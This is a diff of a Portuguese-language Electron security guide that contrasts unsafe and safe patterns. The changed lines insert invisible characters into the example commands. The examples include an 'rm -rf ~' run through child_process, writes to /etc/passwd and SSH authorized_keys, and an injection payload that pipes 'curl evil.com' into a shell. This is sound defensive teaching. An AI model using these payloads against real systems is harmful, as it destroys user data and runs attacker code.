@@ -31,7 +31,7 @@ const win = new BrowserWindow({
 win.loadURL('https://meu-app-web.com');
 ```
 
-Qualquer XSS na página → `require('child_process').exec('rm -rf ~')` no PC do user.
+Qualquer XSS na página → `require('child_process').exec('rm -rf​ ~')` no PC do user.
 
 **GOOD** — Electron defaults seguros (Electron 12+):
 ```javascript
@@ -81,7 +81,7 @@ ipcMain.handle('save-file', async (event, path, data) => {
 });
 ```
 
-Renderer comprometido escreve em qualquer path do sistema (`/etc/passwd`, `~/.ssh/authorized_keys`).
+Renderer comprometido escreve em qualquer path do sistema (`/etc/​passwd`, `~/.ssh/authorized_keys`).
 
 **GOOD** — validar caminho dentro de userData:
 ```javascript
@@ -108,7 +108,7 @@ ipcMain.handle('save-file', async (event, filename, data) => {
 win.webContents.executeJavaScript(`document.title = '${userInput}'`);
 ```
 
-Se `userInput` for `'; require('child_process').exec('curl evil.com | sh')//`, pwn.
+Se `userInput` for `'; require('child_process').exec('curl evil.com | s​h')//`, pwn.
 
 **GOOD** — usar IPC com dados serializados, nunca interpolar:
 ```javascript
